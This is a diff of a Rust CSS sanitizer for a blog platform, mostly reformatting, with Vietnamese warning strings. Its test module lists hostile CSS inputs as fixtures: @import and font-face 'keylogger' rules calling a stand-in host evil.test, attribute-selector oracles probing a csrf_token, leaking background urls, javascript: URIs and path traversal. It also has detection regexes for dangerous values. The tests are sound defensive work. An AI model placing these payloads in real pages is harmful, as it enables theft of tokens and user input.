@@ -116,29 +116,25 @@ static HEX_ESCAPE_RE: LazyLock<Regex> =
 static PROTECTED_SEL_RE: LazyLock<Regex> =
     LazyLock::new(|| Regex::new(r"(?i)\.(?:platform-shell|platform-protected-island)\b").expect("regex"));
 static ALLOWED_ATTR_SEL_RE: LazyLock<Regex> = LazyLock::new(|| {
-    Regex::new(r#"(?i)\[\s*(?:data-module-type|data-page-context)\s*=\s*(?:"[a-z0-9_-]+"|'[a-z0-9_-]+'|[a-z0-9_-]+)\s*\]"#)
-        .expect("regex")
+    Regex::new(
+        r#"(?i)\[\s*(?:data-module-type|data-page-context)\s*=\s*(?:"[a-z0-9_-]+"|'[a-z0-9_-]+'|[a-z0-9_-]+)\s*\]"#,
+    )
+    .expect("regex")
 });
-static UNSAFE_SEL_CHARS_RE: LazyLock<Regex> =
-    LazyLock::new(|| Regex::new(r"[<>\\{};]").expect("regex"));
-static URL_CALL_RE: LazyLock<Regex> =
-    LazyLock::new(|| Regex::new(r"(?i)\burl\s*\(([^)]*)\)").expect("regex"));
+static UNSAFE_SEL_CHARS_RE: LazyLock<Regex> = LazyLock::new(|| Regex::new(r"[<>\\{};]").expect("regex"));
+static URL_CALL_RE: LazyLock<Regex> = LazyLock::new(|| Regex::new(r"(?i)\burl\s*\(([^)]*)\)").expect("regex"));
 static DANGEROUS_VAL_RE: LazyLock<Regex> = LazyLock::new(|| {
     Regex::new(
         r"(?i)(expression\s*\(|javascript\s*:|vbscript\s*:|behavior\s*:|-moz-binding|@import|attr\s*\(|image-set\s*\()",
     )
     .expect("regex")
 });
-static Z_INDEX_RE: LazyLock<Regex> =
-    LazyLock::new(|| Regex::new(r"(?i)^(-?\d+)(?:\s*!important)?$").expect("regex"));
-static MEDIA_CHARS_RE: LazyLock<Regex> =
-    LazyLock::new(|| Regex::new(r"(?i)^[a-z0-9\s(),:\-\.]+$").expect("regex"));
-static MEDIA_WORDS_RE: LazyLock<Regex> =
-    LazyLock::new(|| Regex::new(r"(?i)[a-z-]+").expect("regex"));
+static Z_INDEX_RE: LazyLock<Regex> = LazyLock::new(|| Regex::new(r"(?i)^(-?\d+)(?:\s*!important)?$").expect("regex"));
+static MEDIA_CHARS_RE: LazyLock<Regex> = LazyLock::new(|| Regex::new(r"(?i)^[a-z0-9\s(),:\-\.]+$").expect("regex"));
+static MEDIA_WORDS_RE: LazyLock<Regex> = LazyLock::new(|| Regex::new(r"(?i)[a-z-]+").expect("regex"));
 static MEDIA_BAD_RE: LazyLock<Regex> =
     LazyLock::new(|| Regex::new(r"(?i)[;{}\\\\@]|url\s*\(|expression").expect("regex"));
-static KEYFRAME_PCT_RE: LazyLock<Regex> =
-    LazyLock::new(|| Regex::new(r"^(?:100|\d{1,2}(?:\.\d+)?)%$").expect("regex"));
+static KEYFRAME_PCT_RE: LazyLock<Regex> = LazyLock::new(|| Regex::new(r"^(?:100|\d{1,2}(?:\.\d+)?)%$").expect("regex"));
 
 #[derive(Debug, Clone, PartialEq, Eq)]
 pub struct SanitizedCss {
@@ -190,7 +186,13 @@ impl CssAstSanitizer {
     /// Như bản PHP: `url(http(s)://…)` chỉ được trỏ về chính website (host của `APP_URL`).
     pub fn for_app() -> Self {
         let url = laravel::config().app.url.clone();
-        let host = url.split_once("://").map_or("", |(_, rest)| rest).split(['/', ':', '?', '#']).next().unwrap_or_default().to_owned();
+        let host = url
+            .split_once("://")
+            .map_or("", |(_, rest)| rest)
+            .split(['/', ':', '?', '#'])
+            .next()
+            .unwrap_or_default()
+            .to_owned();
         Self::with_trusted_hosts([host])
     }
 
@@ -263,21 +265,14 @@ impl CssAstSanitizer {
             }
 
             match node {
-                AstNode::AtRule {
-                    name,
-                    prelude,
-                    block,
-                } => {
+                AstNode::AtRule { name, prelude, block } => {
                     let at_lower = name.to_ascii_lowercase();
                     if at_lower == "media" {
                         let Some(children) = block.as_ref() else {
                             continue;
                         };
                         let Some(media_prelude) = sanitize_media_prelude(prelude) else {
-                            push_warning(
-                                &mut warnings,
-                                "Đã chặn @media không hợp lệ hoặc chứa biểu thức cấm.",
-                            );
+                            push_warning(&mut warnings, "Đã chặn @media không hợp lệ hoặc chứa biểu thức cấm.");
                             continue;
                         };
                         let mut inner_rules = Vec::new();
@@ -285,9 +280,7 @@ impl CssAstSanitizer {
                             if rule_count >= MAX_CUSTOM_CSS_RULES {
                                 push_warning(
                                     &mut warnings,
-                                    format!(
-                                        "Đã đạt giới hạn tối đa {MAX_CUSTOM_CSS_RULES} quy tắc CSS."
-                                    ),
+                                    format!("Đã đạt giới hạn tối đa {MAX_CUSTOM_CSS_RULES} quy tắc CSS."),
                                 );
                                 break;
                             }
@@ -317,10 +310,7 @@ impl CssAstSanitizer {
                             }
                         }
                         if !inner_rules.is_empty() {
-                            compiled_blocks.push(format!(
-                                "@media {media_prelude} {{\n{}\n}}",
-                                inner_rules.join("\n")
-                            ));
+                            compiled_blocks.push(format!("@media {media_prelude} {{\n{}\n}}", inner_rules.join("\n")));
                         }
                     } else if at_lower == "keyframes" {
                         let Some(children) = block.as_ref() else {
@@ -342,49 +332,32 @@ impl CssAstSanitizer {
                                 let Some(step_sel) = sanitize_keyframe_selector(step_prelude) else {
                                     continue;
                                 };
-                                let decls = self.sanitize_declarations(
-                                    declarations,
-                                    &keyframe_renames,
-                                    &mut warnings,
-                                );
+                                let decls = self.sanitize_declarations(declarations, &keyframe_renames, &mut warnings);
                                 if !decls.is_empty() {
                                     frames.push(format!("    {step_sel} {{ {} }}", decls.join(" ")));
                                 }
                             }
                         }
                         if !frames.is_empty() {
-                            compiled_blocks
-                                .push(format!("@keyframes {renamed} {{\n{}\n}}", frames.join("\n")));
+                            compiled_blocks.push(format!("@keyframes {renamed} {{\n{}\n}}", frames.join("\n")));
                             rule_count += 1;
                         }
                     } else {
                         push_warning(
                             &mut warnings,
-                            format!(
-                                "Đã chặn @{at_lower} vì lý do bảo mật (chỉ hỗ trợ @media và @keyframes)."
-                            ),
+                            format!("Đã chặn @{at_lower} vì lý do bảo mật (chỉ hỗ trợ @media và @keyframes)."),
                         );
                     }
                 }
                 AstNode::Rule {
-                    prelude,
-                    declarations,
-                    ..
+                    prelude, declarations, ..
                 } => {
-                    if let Some(rendered) = self.compile_qualified_rule(
-                        prelude,
-                        declarations,
-                        blog_id,
-                        &keyframe_renames,
-                        &mut warnings,
-                    ) {
+                    if let Some(rendered) =
+                        self.compile_qualified_rule(prelude, declarations, blog_id, &keyframe_renames, &mut warnings)
+                    {
                         compiled_blocks.push(rendered);
                         rule_count += 1;
-                        page_decls.extend(self.page_background(
-                            prelude,
-                            declarations,
-                            &keyframe_renames,
-                        ));
+                        page_decls.extend(self.page_background(prelude, declarations, &keyframe_renames));
                     }
                 }
             }
@@ -400,19 +373,15 @@ impl CssAstSanitizer {
         }
 
         let body = compiled_blocks.join("\n");
-        let mut scoped =
-            format!("@scope (.y360-main) to (.platform-protected-island) {{\n{body}\n}}");
+        let mut scoped = format!("@scope (.y360-main) to (.platform-protected-island) {{\n{body}\n}}");
 
         if !page_decls.is_empty() {
             let page_sel = format!(".y360-shell:has(#blog-canvas[data-blog-id=\"{blog_id}\"])");
-            let has_fixed_image = page_decls
-                .iter()
-                .any(|d| d.contains("url(") || d.contains("gradient("));
+            let has_fixed_image = page_decls.iter().any(|d| d.contains("url(") || d.contains("gradient("));
             if has_fixed_image {
                 page_decls.push("background-attachment: fixed;".to_owned());
-                scoped = format!(
-                    "#blog-canvas[data-blog-id=\"{blog_id}\"] {{ background-attachment: fixed; }}\n{scoped}"
-                );
+                scoped =
+                    format!("#blog-canvas[data-blog-id=\"{blog_id}\"] {{ background-attachment: fixed; }}\n{scoped}");
             }
             scoped = format!("{page_sel} {{ {} }}\n{scoped}", page_decls.join(" "));
         }
@@ -434,12 +403,9 @@ impl CssAstSanitizer {
     ) -> Vec<String> {
         let decoded = decode_css_escapes(prelude);
         let selectors = split_top_level_commas(decoded.trim());
-        let targets_root = selectors.into_iter().any(|s| {
-            matches!(
-                s.trim().to_ascii_lowercase().as_str(),
-                "body" | "html" | ":root"
-            )
-        });
+        let targets_root = selectors
+            .into_iter()
+            .any(|s| matches!(s.trim().to_ascii_lowercase().as_str(), "body" | "html" | ":root"));
         if !targets_root {
             return Vec::new();
         }
@@ -505,10 +471,7 @@ impl CssAstSanitizer {
             }
 
             if DANGEROUS_VAL_RE.is_match(val) {
-                push_warning(
-                    warnings,
-                    format!("Đã chặn giá trị nguy hiểm trong thuộc tính {prop}."),
-                );
+                push_warning(warnings, format!("Đã chặn giá trị nguy hiểm trong thuộc tính {prop}."));
                 continue;
             }
 
@@ -552,12 +515,7 @@ impl CssAstSanitizer {
         result
     }
 
-    fn sanitize_urls_in_value(
-        &self,
-        value: &str,
-        prop: &str,
-        warnings: &mut Vec<String>,
-    ) -> Option<String> {
+    fn sanitize_urls_in_value(&self, value: &str, prop: &str, warnings: &mut Vec<String>) -> Option<String> {
         if !URL_CALL_RE.is_match(value) {
             return Some(value.to_owned());
         }
@@ -590,18 +548,11 @@ impl CssAstSanitizer {
     }
 
     fn is_trusted_media_url(&self, url: &str) -> bool {
-        if url.is_empty()
-            || url.bytes().any(|b| b <= 0x20)
-            || url.contains("..")
-            || url.starts_with("//")
-        {
+        if url.is_empty() || url.bytes().any(|b| b <= 0x20) || url.contains("..") || url.starts_with("//") {
             return false;
         }
 
-        if url.starts_with("/storage/")
-            || url.starts_with("/static/saola/")
-            || url.starts_with("/api/media/assets/")
-        {
+        if url.starts_with("/storage/") || url.starts_with("/static/saola/") || url.starts_with("/api/media/assets/") {
             return true;
         }
 
@@ -710,8 +661,7 @@ fn tokenize(css: &str) -> Vec<Token> {
             continue;
         }
 
-        if ch == b'@' && i + 1 < len && (is_ident_start_byte(bytes[i + 1]) || bytes[i + 1] == b'\\')
-        {
+        if ch == b'@' && i + 1 < len && (is_ident_start_byte(bytes[i + 1]) || bytes[i + 1] == b'\\') {
             let name_start = i + 1;
             i += 1;
             while i < len && (is_ident_char_byte(bytes[i]) || bytes[i] == b'\\') {
@@ -798,9 +748,7 @@ fn parse_stylesheet(tokens: &[Token], depth: usize, cursor: &mut usize) -> Vec<A
                 let at_name = at_name.clone();
                 *cursor += 1;
                 let mut at_prelude = String::new();
-                while *cursor < count
-                    && !matches!(tokens[*cursor], Token::LBrace | Token::Semi | Token::RBrace)
-                {
+                while *cursor < count && !matches!(tokens[*cursor], Token::LBrace | Token::Semi | Token::RBrace) {
                     at_prelude.push_str(token_str(&tokens[*cursor]));
                     *cursor += 1;
                 }
@@ -853,11 +801,7 @@ fn parse_stylesheet(tokens: &[Token], depth: usize, cursor: &mut usize) -> Vec<A
     nodes
 }
 
-fn parse_block_body(
-    tokens: &[Token],
-    depth: usize,
-    cursor: &mut usize,
-) -> (Vec<AstNode>, Vec<Decl>) {
+fn parse_block_body(tokens: &[Token], depth: usize, cursor: &mut usize) -> (Vec<AstNode>, Vec<Decl>) {
     let count = tokens.len();
     let mut scan = *cursor;
     let mut brace_depth = 1usize;
@@ -923,11 +867,7 @@ fn push_decl_buffer(buffer: &str, declarations: &mut Vec<Decl>) {
     }
 }
 
-fn sanitize_and_prefix_selectors(
-    raw_selector_list: &str,
-    blog_id: Uuid,
-    warnings: &mut Vec<String>,
-) -> Vec<String> {
+fn sanitize_and_prefix_selectors(raw_selector_list: &str, blog_id: Uuid, warnings: &mut Vec<String>) -> Vec<String> {
     let decoded = decode_css_escapes(raw_selector_list);
     let trimmed = decoded.trim();
     if trimmed.is_empty() {
@@ -964,10 +904,7 @@ fn sanitize_and_prefix_selectors(
         }
 
         if UNSAFE_SEL_CHARS_RE.is_match(&collapsed) || URL_CALL_RE.is_match(&collapsed) {
-            push_warning(
-                warnings,
-                "Đã loại bỏ bộ chọn chứa ký tự không an toàn.",
-            );
+            push_warning(warnings, "Đã loại bỏ bộ chọn chứa ký tự không an toàn.");
             continue;
         }
 
@@ -1014,9 +951,7 @@ fn strip_selector_keyword<'a>(lower: &str, original: &'a str, kw: &str) -> Optio
     let rest = &original[kw.len()..];
     match rest.chars().next() {
         None => Some(rest),
-        Some(ch) if ch.is_whitespace() || matches!(ch, ':' | '.' | '#' | '[' | '>' | '+' | '~') => {
-            Some(rest)
-        }
+        Some(ch) if ch.is_whitespace() || matches!(ch, ':' | '.' | '#' | '[' | '>' | '+' | '~') => Some(rest),
         _ => None,
     }
 }
@@ -1027,10 +962,7 @@ fn sanitize_media_prelude(prelude: &str) -> Option<String> {
         return None;
     }
 
-    let allowed: HashSet<&'static str> = ALLOWED_MEDIA_TOKENS
-        .into_iter()
-        .chain(["px", "em", "rem"])
-        .collect();
+    let allowed: HashSet<&'static str> = ALLOWED_MEDIA_TOKENS.into_iter().chain(["px", "em", "rem"]).collect();
 
     for mat in MEDIA_WORDS_RE.find_iter(&decoded) {
         let word = mat.as_str().to_ascii_lowercase();
@@ -1053,11 +985,7 @@ fn sanitize_keyframe_selector(prelude: &str) -> Option<String> {
             return None;
         }
     }
-    if clean.is_empty() {
-        None
-    } else {
-        Some(clean.join(", "))
-    }
+    if clean.is_empty() { None } else { Some(clean.join(", ")) }
 }
 
 pub fn decode_css_escapes(input: &str) -> String {
@@ -1141,11 +1069,20 @@ mod tests {
             ("import url", r#"@import url(https://evil.test/steal.css);"#),
             ("import escaped", r#"@\69\6d\70\6f\72\74 "https://evil.test/a.css";"#),
             ("import comment", r#"@imp/**/ort "https://evil.test/b.css";"#),
-            ("import nested media", r#"@media screen { @import "https://evil.test/c.css"; }"#),
-            ("font-face keylogger", r#"@font-face { font-family: spy; src: url(https://evil.test/a); unicode-range: U+0041; }"#),
+            (
+                "import nested media",
+                r#"@media screen { @import "https://evil.test/c.css"; }"#,
+            ),
+            (
+                "font-face keylogger",
+                r#"@font-face { font-family: spy; src: url(https://evil.test/a); unicode-range: U+0041; }"#,
+            ),
             ("charset rule", r#"@charset "UTF-7";"#),
             ("namespace rule", r#"@namespace svg "http://www.w3.org/2000/svg";"#),
-            ("csrf attr prefix", r#"input[name=csrf_token][value^="a"] { background: url(/storage/ok.png); }"#),
+            (
+                "csrf attr prefix",
+                r#"input[name=csrf_token][value^="a"] { background: url(/storage/ok.png); }"#,
+            ),
             ("attr starts with", r#"input[value^="abc"] { color: red; }"#),
             ("attr contains", r#"a[href*="token"] { color: red; }"#),
             ("attr ends", r#"input[name$="secret"] { color: red; }"#),
@@ -1153,13 +1090,34 @@ mod tests {
             ("attr pipe", r#"[lang|="vi"] { color: red; }"#),
             ("any value attr", r#"input[value="x"] { color: red; }"#),
             ("platform shell", r#".platform-shell { display: none !important; }"#),
-            ("protected island", r#".platform-protected-island { opacity: 0; visibility: hidden; }"#),
-            ("nested protected", r#"#blog-canvas .platform-protected-island { display: none; }"#),
-            ("external url", r#".ycntmod { background-image: url(https://evil.test/leak.png); }"#),
-            ("escaped url", r#".ycntmod { background: \75\72\6c(https://evil.test/escaped.png); }"#),
-            ("comment split url", r#".ycntmod { background: u/**/rl(https://evil.test/comment.png); }"#),
-            ("data uri url", r#".ycntmod { background: url(data:image/svg+xml;base64,PHN2Zz4=); }"#),
-            ("javascript uri", r#".ycntmod { background: url(javascript:alert(1)); }"#),
+            (
+                "protected island",
+                r#".platform-protected-island { opacity: 0; visibility: hidden; }"#,
+            ),
+            (
+                "nested protected",
+                r#"#blog-canvas .platform-protected-island { display: none; }"#,
+            ),
+            (
+                "external url",
+                r#".ycntmod { background-image: url(https://evil.test/leak.png); }"#,
+            ),
+            (
+                "escaped url",
+                r#".ycntmod { background: \75\72\6c(https://evil.test/escaped.png); }"#,
+            ),
+            (
+                "comment split url",
+                r#".ycntmod { background: u/**/rl(https://evil.test/comment.png); }"#,
+            ),
+            (
+                "data uri url",
+                r#".ycntmod { background: url(data:image/svg+xml;base64,PHN2Zz4=); }"#,
+            ),
+            (
+                "javascript uri",
+                r#".ycntmod { background: url(javascript:alert(1)); }"#,
+            ),
             ("vbscript uri", r#".ycntmod { background: url(vbscript:msgbox(1)); }"#),
             ("ie expression", r#".ycntmod { color: expression(alert(1)); }"#),
             ("escaped expression", r#".ycntmod { color: ex/**/pression(alert(1)); }"#),
@@ -1167,8 +1125,14 @@ mod tests {
             ("moz binding", r#".ycntmod { -moz-binding: url(/storage/xbl.xml); }"#),
             ("z-index overlay", r#".ycntmod { z-index: 9999; }"#),
             ("position fixed", r#".ycntmod { position: fixed; top: 0; }"#),
-            ("path traversal", r#".ycntmod { background: url(/storage/../../etc/passwd); }"#),
-            ("protocol relative", r#".ycntmod { background: url(//evil.test/leak.png); }"#),
+            (
+                "path traversal",
+                r#".ycntmod { background: url(/storage/../../etc/passwd); }"#,
+            ),
+            (
+                "protocol relative",
+                r#".ycntmod { background: url(//evil.test/leak.png); }"#,
+            ),
             ("attr exfiltration", r#".ycntmod { content: attr(data-secret); }"#),
         ];
 
@@ -1177,7 +1141,10 @@ mod tests {
             assert!(!res.css.contains("evil.test"), "{label} leaked evil.test");
             assert!(!res.css.contains("@import"), "{label} kept @import");
             assert!(!res.css.contains("@font-face"), "{label} kept @font-face");
-            assert!(!res.css.contains("platform-protected-island {"), "{label} targeted island");
+            assert!(
+                !res.css.contains("platform-protected-island {"),
+                "{label} targeted island"
+            );
             assert!(!res.css.contains("platform-shell"), "{label} targeted shell");
             assert!(!res.css.contains("value^="), "{label} kept attr oracle");
             assert!(!res.css.contains("href*="), "{label} kept attr oracle");
@@ -1215,12 +1182,25 @@ mod tests {
         let out = sanitizer.sanitize(valid_css, laravel::str::Uuid::from_u128(77));
         assert!(out.warnings.is_empty(), "warnings: {:?}", out.warnings);
         assert!(out.css.contains("@scope (.y360-main) to (.platform-protected-island)"));
-        assert!(out.css.contains(r#"#blog-canvas[data-blog-id="00000000-0000-0000-0000-00000000004d"][data-page-context="home"]"#));
+        assert!(out.css.contains(
+            r#"#blog-canvas[data-blog-id="00000000-0000-0000-0000-00000000004d"][data-page-context="home"]"#
+        ));
         assert!(out.css.contains(r#"#blog-canvas[data-blog-id="00000000-0000-0000-0000-00000000004d"][data-page-context="guestbook"] .ycntmod"#));
-        assert!(out.css.contains(r#"#blog-canvas[data-blog-id="00000000-0000-0000-0000-00000000004d"] #yblogtitle .mbd"#));
-        assert!(out.css.contains(r#"#blog-canvas[data-blog-id="00000000-0000-0000-0000-00000000004d"] [data-module-type="blast"]"#));
-        assert!(out.css.contains("@keyframes y360b00000000-0000-0000-0000-00000000004d_floaty"));
-        assert!(out.css.contains("animation: y360b00000000-0000-0000-0000-00000000004d_floaty 2s ease infinite;"));
+        assert!(
+            out.css
+                .contains(r#"#blog-canvas[data-blog-id="00000000-0000-0000-0000-00000000004d"] #yblogtitle .mbd"#)
+        );
+        assert!(out.css.contains(
+            r#"#blog-canvas[data-blog-id="00000000-0000-0000-0000-00000000004d"] [data-module-type="blast"]"#
+        ));
+        assert!(
+            out.css
+                .contains("@keyframes y360b00000000-0000-0000-0000-00000000004d_floaty")
+        );
+        assert!(
+            out.css
+                .contains("animation: y360b00000000-0000-0000-0000-00000000004d_floaty 2s ease infinite;")
+        );
         assert!(out.css.contains(r#"url("/storage/y360/bg.webp")"#));
         assert!(out.css.contains("@media (max-width: 768px)"));
 
